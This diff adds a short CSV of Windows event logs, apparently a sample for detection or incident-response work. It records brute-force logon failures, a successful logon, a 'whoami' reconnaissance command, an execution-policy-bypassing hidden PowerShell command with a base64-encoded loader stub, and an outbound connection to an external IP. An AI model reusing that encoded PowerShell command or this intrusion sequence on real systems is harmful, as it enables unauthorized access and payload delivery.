@@ -1,0 +1,10 @@
+Time,EventID,Host,User,Image,CommandLine,ParentImage,SourceIp,DestinationIp,DestinationPort
+2023-10-27T08:14:02Z,4625,DB-PROD-01,svc_dbadmin,-,-,-,192.168.50.15,-,-
+2023-10-27T08:14:05Z,4625,DB-PROD-01,svc_dbadmin,-,-,-,192.168.50.15,-,-
+2023-10-27T08:14:08Z,4625,DB-PROD-01,svc_dbadmin,-,-,-,192.168.50.15,-,-
+2023-10-27T08:14:12Z,4625,DB-PROD-01,svc_dbadmin,-,-,-,192.168.50.15,-,-
+2023-10-27T08:14:15Z,4625,DB-PROD-01,svc_dbadmin,-,-,-,192.168.50.15,-,-
+2023-10-27T08:14:20Z,4624,DB-PROD-01,svc_dbadmin,-,-,-,192.168.50.15,-,-
+2023-10-27T08:14:25Z,1,DB-PROD-01,svc_dbadmin,C:\Windows\System32\cmd.exe,"cmd.exe /c whoami",C:\Windows\System32\svchost.exe,-,-,-
+2023-10-27T08:15:10Z,1,DB-PROD-01,svc_dbadmin,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -Enc JABzACAAPQAgAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABJAE8ALgBNAGUAbQBvAHIAeQBTAHQAcgBlAGEAbQAoAFsAQwBvAG4AdgBlAHIAdABdADoAOgBGAHIAbwBtAEIAYQBzAGUANgA0AFMAdAByAGkAbgBnACgAIgBIADRAcwBJAEEAQQBBAEEAQQBBAEEAQQAvAC4ALgAuACIAKQApADsA",C:\Windows\System32\cmd.exe,-,-,-
+2023-10-27T08:15:15Z,3,DB-PROD-01,svc_dbadmin,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,-,-,10.0.50.100,185.15.20.55,443
